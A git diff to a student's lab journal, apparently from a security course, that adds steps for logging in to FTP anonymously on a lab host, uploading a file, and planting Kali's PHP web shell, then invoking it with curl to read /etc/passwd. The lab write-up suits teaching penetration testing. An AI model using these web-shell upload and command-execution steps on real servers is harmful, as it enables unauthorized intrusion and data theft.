@@ -11,7 +11,7 @@ Then I took those open ports and ran a detailed scan against them
 The detailed scan revealed a web service
 ![image](https://github.com/Duncanqwe/SEC-335/assets/70866959/81b04b1c-058e-4e6a-9ca6-f2010b6fc3a5)
 
-### Exploiting FTP
+## Exploiting FTP
 * We saw that FTP (port 21) was one of the open ports listed on the detailed scan, there is a known [exploit](https://book.hacktricks.xyz/network-services-pentesting/pentesting-ftp) with FTP.
 
 [Source](https://book.hacktricks.xyz/network-services-pentesting/pentesting-ftp)
@@ -23,4 +23,19 @@ Steps:
    1. Format: it works just like SSH `ftp <user>@<IP>`
    1. What I used`ftp anonymous@10.0.5.25`
 2. Choose a directory to move into `cd upload`
-3. 
+3. Then to move the test file I moved to a local directory
+   1. `lcd ~/sec-350/tech-journal/sec-350/week7/`
+   2. `put supersecrettestfile.txt` to move the file
+   3. `ls` to confirm
+
+* I then repeated to process to make a backdoor on the web server
+1. Used the simple php backdoor provided by Kali at `/usr/share/webshells/php/simple-backdoor.php`
+   1. Used `cp` to copy the backdoor to my tech journal under a different name `cp simple.backdoor.php ~/sec-350/tech-journal/sec-350/week7/Deane_BD.php`
+2. I then repeated the same process
+   1. `ftp anonymous@10.0.5.25`
+   2. `cd upload`
+   3. `lcd ~/sec-350/tech-journal/sec-350/week7/`
+   4. `put Deane_BD.php`
+3. To test this either curl the web server or directly search it with `curl http://10.0.5.25/upload/Deane_BD.php?cmd=cat+/etc/passwd`
+
+![image](https://github.com/Duncanqwe/SEC-335/assets/70866959/a6779abb-1ead-4cad-bf8f-f3573d254090)
